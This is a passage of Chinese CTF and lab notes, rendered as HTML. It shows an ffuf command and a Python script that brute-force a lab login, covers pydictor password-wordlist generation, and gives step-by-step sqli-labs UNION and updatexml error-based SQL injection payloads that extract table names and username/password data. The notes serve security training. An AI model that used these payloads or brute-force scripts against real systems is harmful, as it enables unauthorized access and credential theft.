+<pre class="code" data-lang="bash"><code>ffuf -u http://10.22.108.112:35094/login.php \
+  -X POST \
+  -H "Content-Type: application/x-www-form-urlencoded" \
+  -d "username=admin&amp;password=FUZZ" \
+  -w results/sedb_093532.txt \
+  -fr "用户名或密码错误"</code></pre>
+<p><code>-fr</code> 会过滤掉所有包含“用户名或密码错误”的响应，剩下的就是命中项。</p>
+<h5>用 Python 脚本</h5>
+<pre class="code" data-lang="python"><code>import urllib.request, urllib.parse
+
+url = "http://10.22.108.112:35094/login.php"
+err = "用户名或密码错误"
+
+for line in open("results/sedb_093532.txt", encoding="utf-8"):
+    pw = line.rstrip("\n")
+    data = urllib.parse.urlencode({"username": "admin", "password": pw}).encode()
+    req = urllib.request.Request(url, data=data, headers={"User-Agent": "Mozilla/5.0"})
+    body = urllib.request.urlopen(req, timeout=10).read().decode("utf-8", "ignore")
+    if err not in body:
+        print("FOUND:", repr(pw))
+        print(body)
+        break</code></pre>
+<p>题目量级只有几千条，单线程也很快；如果字典到几十万条，再加线程池。</p>
+<h4>8. 常见问题</h4>
+<ol><li><strong><code>set birth</code> 没反应</strong>  </li></ol>
+<p>   生日必须是 8 位纯数字，<code>2003-03-21</code>、<code>030321</code> 这种格式不行，要写 <code>20030321</code>。</p>
+<ol><li><strong><code>set phone</code> 没反应</strong>  </li></ol>
+<p>   手机号必须是 11 位数字。</p>
+<ol><li><strong><code>run</code> 报错或没生成文件</strong>  </li></ol>
+<p>   先 <code>show</code> 确认至少设置了一个字段；<code>results/</code> 目录要有写权限。</p>
+<ol><li><strong>中文姓名怎么填</strong>  </li></ol>
+<p>   <code>cname</code> 可以填中文 <code>向问天</code>，也可以填拼音 <code>xiangwentian</code>。如果控制台编码有问题，建议先用拼音；需要中文组合时再单独用 UTF-8 环境生成。</p>
+<ol><li><strong>字典跑完没命中</strong>  </li></ol>
+<p>   先确认用户名是不是 <code>admin</code>，再尝试：</p>
+<ul><li>补 <code>usedpwd</code>、<code>usedchar</code>、<code>otherdate</code></li><li>打开 <code>leet 1</code></li><li>把 <code>sname</code> 换成 <code>xiangwt</code>、<code>xwentian</code> 等不同简拼写法</li><li>确认目标页面的错误提示文字，过滤器不要写错</li></ul>
+<p>核心思路就是：<strong>信息越全，字典越贴近目标；pydictor 负责把“人可能怎么组合”穷举出来，你负责把结果喂给登录接口。</strong></p></section><section class="card" id="s4" data-text="pydictor 字典生成 pydictor 用于按规则生成密码字典，供授权的口令审计 / 靶场爆破使用。 生成生日密码 - -plug birthday ：使用生日插件，按日期区间生成候选密码。 - 日期区间： 19950101 ~ 19951231 。 - --len 6 8 ：输出密码长度范围为 6~8 位。 生成四位纯数字密码 - -base d ：基础字符集为数字 0-9 。 - --len 4 4 ：长度范围起止相同，即固定 4 位。 - -o 文件名.txt ：可选，指定输出文件。 常用基础字符集 参数 含义 :--: --- d 数字 0-9 l 小写字母 a-z c 大写字母 a-z s 特殊字符 - 可组合使用，如 -base dl 表示数字 + 小写字母。 - 组合越多、长度越长，字典体积增长越快，建议先收窄范围再生成。"><h2>pydictor 字典生成</h2><div class="src">工具/pydictor-生日与数字字典生成.md</div><h3>pydictor 字典生成</h3>
+<p>pydictor 用于按规则生成密码字典，供授权的口令审计 / 靶场爆破使用。</p>
+<h4>生成生日密码</h4>
+<pre class="code" data-lang="bash"><code>python pydictor.py -plug birthday 19950101 19951231 --len 6 8</code></pre>
+<ul><li><code>-plug birthday</code>：使用生日插件，按日期区间生成候选密码。</li><li>日期区间：<code>19950101</code> ~ <code>19951231</code>。</li><li><code>--len 6 8</code>：输出密码长度范围为 6~8 位。</li></ul>
+<h4>生成四位纯数字密码</h4>
+<pre class="code" data-lang="bash"><code>python pydictor.py -base d --len 4 4</code></pre>
+<ul><li><code>-base d</code>：基础字符集为数字 <code>0-9</code>。</li><li><code>--len 4 4</code>：长度范围起止相同，即固定 4 位。</li><li><code>-o 文件名.txt</code>：可选，指定输出文件。</li></ul>
+<h4>常用基础字符集</h4>
+<div class="tw"><table><thead><tr><th>参数</th><th>含义</th></tr></thead><tbody><tr><td><code>d</code></td><td>数字 <code>0-9</code></td></tr><tr><td><code>L</code></td><td>小写字母 <code>a-z</code></td></tr><tr><td><code>C</code></td><td>大写字母 <code>A-Z</code></td></tr><tr><td><code>s</code></td><td>特殊字符</td></tr></tbody></table></div>
+<ul><li>可组合使用，如 <code>-base dL</code> 表示数字 + 小写字母。</li><li>组合越多、长度越长，字典体积增长越快，建议先收窄范围再生成。</li></ul></section><section class="card" id="s5" data-text="靶场记录 按攻击面归档的 web 靶场笔记。建议按「注入 → 文件 → 编码 → 命令执行」的顺序读， 每一类先看方法论，再看具体题目。 分类 说明 入口 --- --- --- 01 注入 联合查询、报错、盲注、类型判断与绕过 01 web/01 注入 01 web/01 注入/ 02 文件相关 文件包含、伪协议、路径穿越 01 web/02 文件相关 01 web/02 文件相关/ 03 编码与字符集 unicode、url 编码、二维码、rot13 01 web/03 编码与字符集 01 web/03 编码与字符集/ 04 命令执行 管道符、参数拼接、过滤绕过 01 web/04 命令执行 01 web/04 命令执行/ 阅读顺序建议 1. 先读每一类里的「方法论」笔记（例如 sql 注入：注入类型判断与选择 ）； 2. 再读 1–2 道具体题，对照“为什么先试这个”； 3. 最后回到自己的靶场环境复现一遍，记下与笔记不同的地方。"><h2>靶场记录</h2><div class="src">靶场记录/README.md</div><h3>靶场记录</h3>
+<p>按攻击面归档的 Web 靶场笔记。建议按「注入 → 文件 → 编码 → 命令执行」的顺序读， 每一类先看方法论，再看具体题目。</p>
+<div class="tw"><table><thead><tr><th>分类</th><th>说明</th><th>入口</th></tr></thead><tbody><tr><td>01 注入</td><td>联合查询、报错、盲注、类型判断与绕过</td><td><a href="01_Web/01_注入/">01_Web/01_注入</a></td></tr><tr><td>02 文件相关</td><td>文件包含、伪协议、路径穿越</td><td><a href="01_Web/02_文件相关/">01_Web/02_文件相关</a></td></tr><tr><td>03 编码与字符集</td><td>Unicode、URL 编码、二维码、ROT13</td><td><a href="01_Web/03_编码与字符集/">01_Web/03_编码与字符集</a></td></tr><tr><td>04 命令执行</td><td>管道符、参数拼接、过滤绕过</td><td><a href="01_Web/04_命令执行/">01_Web/04_命令执行</a></td></tr></tbody></table></div>
+<h4>阅读顺序建议</h4>
+<ol><li>先读每一类里的「方法论」笔记（例如 <em>SQL 注入：注入类型判断与选择</em>）；</li><li>再读 1–2 道具体题，对照“为什么先试这个”；</li><li>最后回到自己的靶场环境复现一遍，记下与笔记不同的地方。</li></ol></section><section class="card" id="s6" data-text="注入 sql 注入的训练顺序： 先判断类型，再选通道，最后谈绕过 。 笔记 关键点 --- --- sql 注入：类型判断与选择 sql注入-注入类型判断与选择.md 数字/字符、回显/盲注、报错/联合，先分类再动手 mysql 联合查询：字段数与表名 mysql联合查询注入-字段数判断与表名获取.md order by 猜字段、 union select 回显位、 information schema sqli-labs less-1~3：联合查询 %5bsqli-labs%20less-1~3%5d联合查询注入.md 闭合方式、回显位、库名/表名/列名 sqli-labs less-5~6：报错注入 %5bsqli-labs%20less-5~6%5dupdatexml报错注入.md updatexml / extractvalue 的回显与长度限制 极客大挑战 2019 easysql %5b极客大挑战%202019%5deasysql（编码问题）.md 编码/过滤下的 payload 变形 极客大挑战 2019 lovesql %5b极客大挑战%202019%5dlovesql.md 联合查询的完整取数流程 强网杯 2019 随便注 %5b强网杯%202019%5d随便注.md 堆叠注入 / 预处理语句（待补）"><h2>注入</h2><div class="src">靶场记录/01_Web/01_注入/README.md</div><h3>注入</h3>
+<p>SQL 注入的训练顺序：<strong>先判断类型，再选通道，最后谈绕过</strong>。</p>
+<div class="tw"><table><thead><tr><th>笔记</th><th>关键点</th></tr></thead><tbody><tr><td><a href="SQL注入-注入类型判断与选择.md">SQL 注入：类型判断与选择</a></td><td>数字/字符、回显/盲注、报错/联合，先分类再动手</td></tr><tr><td><a href="MySQL联合查询注入-字段数判断与表名获取.md">MySQL 联合查询：字段数与表名</a></td><td><code>ORDER BY</code> 猜字段、<code>UNION SELECT</code> 回显位、<code>information_schema</code></td></tr><tr><td><a href="%5Bsqli-labs%20Less-1~3%5D联合查询注入.md">sqli-labs Less-1~3：联合查询</a></td><td>闭合方式、回显位、库名/表名/列名</td></tr><tr><td><a href="%5Bsqli-labs%20Less-5~6%5Dupdatexml报错注入.md">sqli-labs Less-5~6：报错注入</a></td><td><code>updatexml</code>/<code>extractvalue</code> 的回显与长度限制</td></tr><tr><td><a href="%5B极客大挑战%202019%5DEasySQL（编码问题）.md">极客大挑战 2019 EasySQL</a></td><td>编码/过滤下的 payload 变形</td></tr><tr><td><a href="%5B极客大挑战%202019%5DLoveSQL.md">极客大挑战 2019 LoveSQL</a></td><td>联合查询的完整取数流程</td></tr><tr><td><a href="%5B强网杯%202019%5D随便注.md">强网杯 2019 随便注</a></td><td>堆叠注入 / 预处理语句（待补）</td></tr></tbody></table></div></section><section class="card" id="s7" data-text="文件相关 文件类题目的两条主线： 包含 （把文件当代码执行）与 穿越 （把路径读出边界）。 笔记 关键点 --- --- actf2020 新生赛 include（php 伪协议） %5bactf2020%20新生赛%5dinclude（php伪协议）.md php://filter 读源码、 data:// / input 执行的条件 hctf 2018 warmup（路径穿越） %5bhctf%202018%5dwarmup（路径穿越）.md ../ 过滤绕过、 file:// 与白名单的边界"><h2>文件相关</h2><div class="src">靶场记录/01_Web/02_文件相关/README.md</div><h3>文件相关</h3>
+<p>文件类题目的两条主线：<strong>包含</strong>（把文件当代码执行）与<strong>穿越</strong>（把路径读出边界）。</p>
+<div class="tw"><table><thead><tr><th>笔记</th><th>关键点</th></tr></thead><tbody><tr><td><a href="%5BACTF2020%20新生赛%5DInclude（PHP伪协议）.md">ACTF2020 新生赛 Include（PHP 伪协议）</a></td><td><code>php://filter</code> 读源码、<code>data://</code>/<code>input</code> 执行的条件</td></tr><tr><td><a href="%5BHCTF%202018%5DWarmUp（路径穿越）.md">HCTF 2018 WarmUp（路径穿越）</a></td><td><code>../</code> 过滤绕过、<code>file://</code> 与白名单的边界</td></tr></tbody></table></div></section><section class="card" id="s8" data-text="编码与字符集 编码不是“花活”，而是 同一段内容在不同层被解释成不同东西 。这一类笔记关注： 输入在到达漏洞点之前，经过了哪些层（浏览器 → 表单 → url → 后端 → 正则/过滤器）。 笔记 关键点 --- --- unicode 数字与单字符绕过 unicode数字与单字符绕过.md 全角/上标/同形字在数字与关键字过滤里的差异 表单传参与 url 特殊字符编码 表单传参-url特殊字符编码.md + 、 %20 、 %26 在 query/body 中的不同解释 回旋踢（rot13 凯撒密码） 回旋踢（rot13凯撒密码）.md 古典替换密码的识别与还原 二维码（foremost 与 archpr） 二维码（foremost与archrp的使用）.md 从图片/压缩包里恢复隐藏内容"><h2>编码与字符集</h2><div class="src">靶场记录/01_Web/03_编码与字符集/README.md</div><h3>编码与字符集</h3>
+<p>编码不是“花活”，而是<strong>同一段内容在不同层被解释成不同东西</strong>。这一类笔记关注： 输入在到达漏洞点之前，经过了哪些层（浏览器 → 表单 → URL → 后端 → 正则/过滤器）。</p>
+<div class="tw"><table><thead><tr><th>笔记</th><th>关键点</th></tr></thead><tbody><tr><td><a href="Unicode数字与单字符绕过.md">Unicode 数字与单字符绕过</a></td><td>全角/上标/同形字在数字与关键字过滤里的差异</td></tr><tr><td><a href="表单传参-URL特殊字符编码.md">表单传参与 URL 特殊字符编码</a></td><td><code>+</code>、<code>%20</code>、<code>%26</code> 在 query/body 中的不同解释</td></tr><tr><td><a href="回旋踢（ROT13凯撒密码）.md">回旋踢（ROT13 凯撒密码）</a></td><td>古典替换密码的识别与还原</td></tr><tr><td><a href="二维码（foremost与ARCHRP的使用）.md">二维码（foremost 与 ARCHPR）</a></td><td>从图片/压缩包里恢复隐藏内容</td></tr></tbody></table></div></section><section class="card" id="s9" data-text="命令执行 命令执行类题目的入口通常是“把用户输入拼进系统命令”。笔记关注三件事： 1. 怎么确认 ：回显、时间延迟、带外请求； 2. 怎么绕过 ：管道符、分隔符、空格/关键字过滤、编码； 3. 怎么修 ：参数化调用、白名单、最小权限。 笔记 关键点 --- --- php 代码执行：表单参数注入 php代码执行-表单参数注入.md 表单参数直接进入 eval / system 的识别与利用 ping ping ping：管道符命令注入 ping%20ping%20ping-管道符命令注入.md 、 ; 、 $ 等分隔符与空格过滤绕过"><h2>命令执行</h2><div class="src">靶场记录/01_Web/04_命令执行/README.md</div><h3>命令执行</h3>
+<p>命令执行类题目的入口通常是“把用户输入拼进系统命令”。笔记关注三件事：</p>
+<ol><li><strong>怎么确认</strong>：回显、时间延迟、带外请求；</li><li><strong>怎么绕过</strong>：管道符、分隔符、空格/关键字过滤、编码；</li><li><strong>怎么修</strong>：参数化调用、白名单、最小权限。</li></ol>
+<div class="tw"><table><thead><tr><th>笔记</th><th>关键点</th></tr></thead><tbody><tr><td><a href="PHP代码执行-表单参数注入.md">PHP 代码执行：表单参数注入</a></td><td>表单参数直接进入 <code>eval</code>/<code>system</code> 的识别与利用</td></tr><tr><td><a href="Ping%20Ping%20Ping-管道符命令注入.md">Ping Ping Ping：管道符命令注入</a></td><td>`</td><td><code>、</code>;<code>、</code>$()` 等分隔符与空格过滤绕过</td></tr></tbody></table></div></section><section class="card" id="s10" data-text="sql 注入 基本流程 1. 判断字段数（ order by ） 2. 确认回显位（ union select ） 3. 查询库名、表名、列名、数据 判断字段数 - order by n 表示按第 n 列排序，序号超过实际字段数时页面会报错。 - 从 1 开始递增（或二分），报错前的最大序号就是字段数。 - --+ 是注释：url 中 + 会解码为空格，形成 -- ，用于注释掉原 sql 后面的内容。 联合查询获取表名 - union 前后查询的字段数必须一致，否则不会回显。 - id=-1 让原查询返回空，页面只显示 union 的结果； 1,2 用于判断哪一列会回显到页面。 - information schema.tables 是 mysql 自带的元数据表； database 取当前库名， group concat 把多行结果合并成一行。 继续利用 - 查列名：把表换成 information schema.columns - 查数据：把 group concat table name 换成目标字段 - mysql 中 也可作注释，但放在 url 里要编码为 %23"><h2>SQL 注入</h2><div class="src">靶场记录/01_Web/01_注入/MySQL联合查询注入-字段数判断与表名获取.md</div><h3>SQL 注入</h3>
+<h4>基本流程</h4>
+<ol><li>判断字段数（<code>order by</code>）</li><li>确认回显位（<code>union select</code>）</li><li>查询库名、表名、列名、数据</li></ol>
+<h4>判断字段数</h4>
+<pre class="code" data-lang="sql"><code>?id=1' order by 1--+</code></pre>
+<ul><li><code>order by n</code> 表示按第 n 列排序，序号超过实际字段数时页面会报错。</li><li>从 1 开始递增（或二分），报错前的最大序号就是字段数。</li><li><code>--+</code> 是注释：URL 中 <code>+</code> 会解码为空格，形成 <code>-- </code>，用于注释掉原 SQL 后面的内容。</li></ul>
+<h4>联合查询获取表名</h4>
+<pre class="code" data-lang="sql"><code>?id=-1' union select 1,2,group_concat(table_name) from information_schema.tables where table_schema=database()--+</code></pre>
+<ul><li><code>union</code> 前后查询的字段数必须一致，否则不会回显。</li><li><code>id=-1</code> 让原查询返回空，页面只显示 <code>union</code> 的结果；<code>1,2</code> 用于判断哪一列会回显到页面。</li><li><code>information_schema.tables</code> 是 MySQL 自带的元数据表；<code>database()</code> 取当前库名，<code>group_concat()</code> 把多行结果合并成一行。</li></ul>
+<h4>继续利用</h4>
+<ul><li>查列名：把表换成 <code>information_schema.columns</code></li><li>查数据：把 <code>group_concat(table_name)</code> 换成目标字段</li><li>MySQL 中 <code>#</code> 也可作注释，但放在 URL 里要编码为 <code>%23</code></li></ul></section><section class="card" id="s11" data-text="sql注入 - 注入类型判断与选择 先找闭合符号 - 在参数或输入框输入 &#x27; ： - 页面直接报错（ you have an error in your sql syntax... ）→ 单引号闭合成功，且有报错回显。 - 页面不报错但显示异常 → 再试 &quot; 、 、 &#x27; 。 - 登录框等输入 &#x27; 无反应时，大概率是 post 请求，用 burp suite 抓包再测。 根据反馈选择注入方式 页面反馈 注入类型 --- --- and 1=1 正常、 and 1=2 无数据，且页面直接显示查询结果 联合查询注入（union） 输入 &#x27; 直接报错并带出数据库信息 报错注入（如 updatexml ） 无数据回显，只能根据 “you are in / you are not” 判断真假 布尔盲注 正确与错误页面完全一样，只能靠响应时间区分 时间盲注 - 联合查询还要求字段数一致、原查询可为空、页面存在回显位，详见 sqli-labs less-1~3 联合查询注入.md 。 - 无回显时，优先考虑报错注入或布尔盲注。"><h2>SQL注入 - 注入类型判断与选择</h2><div class="src">靶场记录/01_Web/01_注入/SQL注入-注入类型判断与选择.md</div><h3>SQL注入 - 注入类型判断与选择</h3>
+<h4>先找闭合符号</h4>
+<ul><li>在参数或输入框输入 <code>'</code>：</li><li>页面直接报错（<code>You have an error in your SQL syntax...</code>）→ 单引号闭合成功，且有报错回显。</li><li>页面不报错但显示异常 → 再试 <code>"</code>、<code>)</code>、<code>')</code>。</li><li>登录框等输入 <code>'</code> 无反应时，大概率是 POST 请求，用 Burp Suite 抓包再测。</li></ul>
+<h4>根据反馈选择注入方式</h4>
+<div class="tw"><table><thead><tr><th>页面反馈</th><th>注入类型</th></tr></thead><tbody><tr><td><code>and 1=1</code> 正常、<code>and 1=2</code> 无数据，且页面直接显示查询结果</td><td>联合查询注入（Union）</td></tr><tr><td>输入 <code>'</code> 直接报错并带出数据库信息</td><td>报错注入（如 <code>updatexml</code>）</td></tr><tr><td>无数据回显，只能根据 “You are in / You are not” 判断真假</td><td>布尔盲注</td></tr><tr><td>正确与错误页面完全一样，只能靠响应时间区分</td><td>时间盲注</td></tr></tbody></table></div>
+<ul><li>联合查询还要求字段数一致、原查询可为空、页面存在回显位，详见 <code>[sqli-labs Less-1~3]联合查询注入.md</code>。</li><li>无回显时，优先考虑报错注入或布尔盲注。</li></ul></section><section class="card" id="s12" data-text="sqli-labs less-1~3 联合查询注入 适用条件 满足以下条件即可尝试 union 联合注入： 1. 语法可闭合 ：如输入 &#x27; 后页面恢复正常，不再持续报错。 2. 字段数可探测 ：能用 order by 确定列数，保证 union 前后字段数一致。 3. 原查询结果可控 ：传入 -1 等让原查询返回空，避免占用回显位。 4. 页面有回显位 ：union 查询的结果能显示在页面上。 一句话： 语法可闭合、可探测列数、存在回显 → 支持 union 联合注入。 环境准备 - phpstudy 中启用 php 5.6.x，新建站点，根目录指向 sqli-labs。 - 先访问 sql-connections/setup-db.php ，确认初始化成功。 - 进入 less-1/?id=1 开始测试。 通用流程 以下以单引号字符型（less-1）为例；less-2 去掉引号，less-3 把 &#x27; 换成 &#x27; ，其余步骤相同。 1. 闭合并让原查询为空 - 原 sql 形如 where id=&#x27;$id&#x27; ； -1 让原查询为空，确保 union 结果能显示。 - &#x27; 闭合前面的引号； --+ 注释后续 sql（url 中 + 解码为空格，也可用 %20 ）。 - 页面回显 2,3 ，说明第 2、3 列是回显位。 2. 判断字段数 - 递增序号，报错前的最大序号就是字段数；本题为 3 列。 - less-2 中 order by 4 会报 unknown column &#x27;4&#x27; in &#x27;order clause&#x27; ，同样能确认 3 列。 3. 获取版本与当前库名 - @@version 返回 mysql 版本， database 返回当前数据库名（security）。 4. 获取表名 - information schema.tables 保存所有表的元数据， group concat 合并多行表名。 - 得到 emails,referers,uagents,users ，其中 users 通常存放账号数据。 5. 获取列名 - 得到 id,username,password 。 6. 获取数据 - 用 ~ 拼接用户名和密码，便于区分字段。 三关闭合差异 关卡 原 sql 形式 闭合方式 入口 payload :--: --- :--: --- less-1 where id=&#x27;$id&#x27; &#x27; ?id=-1&#x27; union select 1,2,3--+ less-2 where id=$id 无 ?id=-1 union select 1,2,3--+ less-3 where id= &#x27;$id&#x27; &#x27; ?id=-1&#x27; union select 1,2,3--+ - less-1 字符型 ：先用 &#x27; 闭合，再按上面的通用流程取数据。 - less-2 整型 ：参数没有引号包裹，先用 ?id=1 and 1=1 / ?id=1 and 1=2 判断真假回显，再直接 union。 - less-3 括号闭合 ：原 sql 外层还有括号，用 &#x27; 同时闭合单引号和右括号；先用 ?id=1&#x27; and 1=1--+ 和 ?id=1&#x27; and 1=2--+ 确认闭合，再用 ?id=1&#x27; order by 3--+ 确认列数。 - 三关数据库均为 security ，表为 emails,referers,uagents,users ， users 的列为 id,username,password 。 扩展：查询所有数据库名 - information schema.schemata 保存所有数据库的元数据， schema name 是数据库名字段。 - 示例按 3 列构造，实际要与当前查询的字段数一致。 - -- - 用于注释后续 sql，也可用 --+ 或 （url 中需编码为 %23 ）。 - 对比： database 只返回当前库名；查表和列继续用 information schema.tables / columns 。"><h2>[sqli-labs Less-1~3] 联合查询注入</h2><div class="src">靶场记录/01_Web/01_注入/[sqli-labs Less-1~3]联合查询注入.md</div><h3>[sqli-labs Less-1~3] 联合查询注入</h3>
+<h4>适用条件</h4>
+<p>满足以下条件即可尝试 UNION 联合注入：</p>
+<ol><li><strong>语法可闭合</strong>：如输入 <code>')</code> 后页面恢复正常，不再持续报错。</li><li><strong>字段数可探测</strong>：能用 <code>order by</code> 确定列数，保证 union 前后字段数一致。</li><li><strong>原查询结果可控</strong>：传入 <code>-1</code> 等让原查询返回空，避免占用回显位。</li><li><strong>页面有回显位</strong>：union 查询的结果能显示在页面上。</li></ol>
+<p>一句话：<strong>语法可闭合、可探测列数、存在回显 → 支持 UNION 联合注入。</strong></p>
+<h4>环境准备</h4>
+<ul><li>phpStudy 中启用 PHP 5.6.x，新建站点，根目录指向 sqli-labs。</li><li>先访问 <code>sql-connections/setup-db.php</code>，确认初始化成功。</li><li>进入 <code>Less-1/?id=1</code> 开始测试。</li></ul>
+<h4>通用流程</h4>
+<p>以下以单引号字符型（Less-1）为例；Less-2 去掉引号，Less-3 把 <code>'</code> 换成 <code>')</code>，其余步骤相同。</p>
+<h5>1. 闭合并让原查询为空</h5>
+<pre class="code" data-lang="sql"><code>?id=-1' union select 1,2,3--+</code></pre>
+<ul><li>原 SQL 形如 <code>WHERE id='$id'</code>；<code>-1</code> 让原查询为空，确保 union 结果能显示。</li><li><code>'</code> 闭合前面的引号；<code>--+</code> 注释后续 SQL（URL 中 <code>+</code> 解码为空格，也可用 <code>%20</code>）。</li><li>页面回显 <code>2,3</code>，说明第 2、3 列是回显位。</li></ul>
+<h5>2. 判断字段数</h5>
+<pre class="code" data-lang="sql"><code>?id=1' order by 3--+
+?id=1' order by 4--+</code></pre>
+<ul><li>递增序号，报错前的最大序号就是字段数；本题为 3 列。</li><li>Less-2 中 <code>order by 4</code> 会报 <code>Unknown column '4' in 'order clause'</code>，同样能确认 3 列。</li></ul>
+<h5>3. 获取版本与当前库名</h5>
+<pre class="code" data-lang="sql"><code>?id=-1' union select 1,@@version,database()--+</code></pre>
+<ul><li><code>@@version</code> 返回 MySQL 版本，<code>database()</code> 返回当前数据库名（security）。</li></ul>
+<h5>4. 获取表名</h5>
+<pre class="code" data-lang="sql"><code>?id=-1' union select 1,2,group_concat(table_name) from information_schema.tables where table_schema='security'--+</code></pre>
+<ul><li><code>information_schema.tables</code> 保存所有表的元数据，<code>group_concat()</code> 合并多行表名。</li><li>得到 <code>emails,referers,uagents,users</code>，其中 <code>users</code> 通常存放账号数据。</li></ul>
+<h5>5. 获取列名</h5>
+<pre class="code" data-lang="sql"><code>?id=-1' union select 1,2,group_concat(column_name) from information_schema.columns where table_name='users' and table_schema='security'--+</code></pre>
+<ul><li>得到 <code>id,username,password</code>。</li></ul>
+<h5>6. 获取数据</h5>
+<pre class="code" data-lang="sql"><code>?id=-1' union select 1,2,group_concat(username,'~',password) from security.users--+</code></pre>
+<ul><li>用 <code>~</code> 拼接用户名和密码，便于区分字段。</li></ul>
+<h4>三关闭合差异</h4>
+<div class="tw"><table><thead><tr><th>关卡</th><th>原 SQL 形式</th><th>闭合方式</th><th>入口 payload</th></tr></thead><tbody><tr><td>Less-1</td><td><code>WHERE id='$id'</code></td><td><code>'</code></td><td><code>?id=-1' union select 1,2,3--+</code></td></tr><tr><td>Less-2</td><td><code>WHERE id=$id</code></td><td>无</td><td><code>?id=-1 union select 1,2,3--+</code></td></tr><tr><td>Less-3</td><td><code>WHERE id=('$id')</code></td><td><code>')</code></td><td><code>?id=-1') union select 1,2,3--+</code></td></tr></tbody></table></div>
+<ul><li><strong>Less-1 字符型</strong>：先用 <code>'</code> 闭合，再按上面的通用流程取数据。</li><li><strong>Less-2 整型</strong>：参数没有引号包裹，先用 <code>?id=1 and 1=1</code> / <code>?id=1 and 1=2</code> 判断真假回显，再直接 union。</li><li><strong>Less-3 括号闭合</strong>：原 SQL 外层还有括号，用 <code>')</code> 同时闭合单引号和右括号；先用 <code>?id=1') and 1=1--+</code> 和 <code>?id=1') and 1=2--+</code> 确认闭合，再用 <code>?id=1') order by 3--+</code> 确认列数。</li><li>三关数据库均为 <code>security</code>，表为 <code>emails,referers,uagents,users</code>，<code>users</code> 的列为 <code>id,username,password</code>。</li></ul>
+<h4>扩展：查询所有数据库名</h4>
+<pre class="code" data-lang="sql"><code>union select 1,group_concat(schema_name),3 from information_schema.schemata-- -</code></pre>
+<ul><li><code>information_schema.schemata</code> 保存所有数据库的元数据，<code>schema_name</code> 是数据库名字段。</li><li>示例按 3 列构造，实际要与当前查询的字段数一致。</li><li><code>-- -</code> 用于注释后续 SQL，也可用 <code>--+</code> 或 <code>#</code>（URL 中需编码为 <code>%23</code>）。</li><li>对比：<code>database()</code> 只返回当前库名；查表和列继续用 <code>information_schema.tables</code> / <code>columns</code>。</li></ul></section><section class="card" id="s13" data-text="sqli-labs less-5~6 updatexml 报错注入 原理 - updatexml 的第二个参数需要合法 xpath。 - concat 0x7e,... 把查询结果拼进去并使其非法，数据库报错时就会带出结果； 0x7e 即 ~ 。 闭合差异 关卡 闭合符 判断 payload :--: :--: --- less-5 &#x27; &#x27; and 1=1--+ 正常 / &#x27; and 1=2--+ 为空 less-6 &quot; &quot; and 1=1--+ 正常 / &quot; and 1=2--+ 为空 - less-5 ：访问 ?id=1&#x27; 报 you have an error in your sql syntax... ；加 --+ 后恢复 you are in... ，说明单引号闭合成功。 - less-6 ：同理，闭合符换成双引号。 通用步骤（以单引号为例） less-6 把每条 payload 开头的 &#x27; 换成 &quot; 即可。 获取当前数据库名 - 两关均回显 security 。 获取当前用户 - less-6 回显 root@localhost 。 获取数据库版本 - less-6 回显 5.7.26 ；mysql 5.0 以上自带 information schema 库。 爆表名 - table schema=database 也可换成具体库名，如 &#x27;security&#x27; 。 - less-6 回显 emails,referers,uagents,users 。 - group concat 一次输出所有表名，但容易触发长度限制。 爆列名 - less-6 回显 id,username,password 。 爆数据 less-5 的写法（单行读取）： less-6 的写法（一次拼接，容易截断）： 回显长度受限 - updatexml 报错信息通常最多显示约 32 个字符，超长会被截断。 - 配合 limit 逐行读取，并用 substr 分段截取： - substr 字符串, 起始位置, 截取长度 ：第一行从第 1 个字符取 30 个，第二行从第 31 个字符继续。 - less-6 按 limit 0,1 / 1,1 / 2,1 逐行取，payload 结构相同，只是把 &#x27; 换成 &quot; ："><h2>[sqli-labs Less-5~6] updatexml 报错注入</h2><div class="src">靶场记录/01_Web/01_注入/[sqli-labs Less-5~6]updatexml报错注入.md</div><h3>[sqli-labs Less-5~6] updatexml 报错注入</h3>
+<h4>原理</h4>
+<ul><li><code>updatexml()</code> 的第二个参数需要合法 XPath。</li><li><code>concat(0x7e,...)</code> 把查询结果拼进去并使其非法，数据库报错时就会带出结果；<code>0x7e</code> 即 <code>~</code>。</li></ul>
+<h4>闭合差异</h4>
+<div class="tw"><table><thead><tr><th>关卡</th><th>闭合符</th><th>判断 payload</th></tr></thead><tbody><tr><td>Less-5</td><td><code>'</code></td><td><code>' and 1=1--+</code> 正常 / <code>' and 1=2--+</code> 为空</td></tr><tr><td>Less-6</td><td><code>"</code></td><td><code>" and 1=1--+</code> 正常 / <code>" and 1=2--+</code> 为空</td></tr></tbody></table></div>
+<ul><li><strong>Less-5</strong>：访问 <code>?id=1'</code> 报 <code>You have an error in your SQL syntax...</code>；加 <code>--+</code> 后恢复 <code>You are in...</code>，说明单引号闭合成功。</li><li><strong>Less-6</strong>：同理，闭合符换成双引号。</li></ul>
+<h4>通用步骤（以单引号为例）</h4>
+<blockquote><p>Less-6 把每条 payload 开头的 <code>'</code> 换成 <code>"</code> 即可。</p></blockquote>
+<h5>获取当前数据库名</h5>
+<pre class="code" data-lang="sql"><code>' and updatexml(1,concat(0x7e,(select database()),0x7e),1)--+</code></pre>
+<ul><li>两关均回显 <code>security</code>。</li></ul>
+<h5>获取当前用户</h5>
+<pre class="code" data-lang="sql"><code>' and updatexml(1,concat(0x7e,(select user()),0x7e),1)--+</code></pre>
+<ul><li>Less-6 回显 <code>root@localhost</code>。</li></ul>
+<h5>获取数据库版本</h5>
+<pre class="code" data-lang="sql"><code>' and updatexml(1,concat(0x7e,(select version()),0x7e),1)--+</code></pre>
+<ul><li>Less-6 回显 <code>5.7.26</code>；MySQL 5.0 以上自带 <code>information_schema</code> 库。</li></ul>
+<h5>爆表名</h5>
+<pre class="code" data-lang="sql"><code>' and updatexml(1,concat(0x7e,(select group_concat(table_name) from information_schema.tables where table_schema=database()),0x7e),1)--+</code></pre>
+<ul><li><code>table_schema=database()</code> 也可换成具体库名，如 <code>'security'</code>。</li><li>Less-6 回显 <code>emails,referers,uagents,users</code>。</li><li><code>group_concat</code> 一次输出所有表名，但容易触发长度限制。</li></ul>
+<h5>爆列名</h5>
+<pre class="code" data-lang="sql"><code>' and updatexml(1,concat(0x7e,(select group_concat(column_name) from information_schema.columns where table_name='users' and table_schema='security'),0x7e),1)--+</code></pre>
+<ul><li>Less-6 回显 <code>id,username,password</code>。</li></ul>
+<h5>爆数据</h5>
+<p>Less-5 的写法（单行读取）：</p>
+<pre class="code" data-lang="sql"><code>' and updatexml(1,concat(0x7e,(select concat(username,':',password) from users limit 0,1),0x7e),1)--+</code></pre>
+<p>Less-6 的写法（一次拼接，容易截断）：</p>
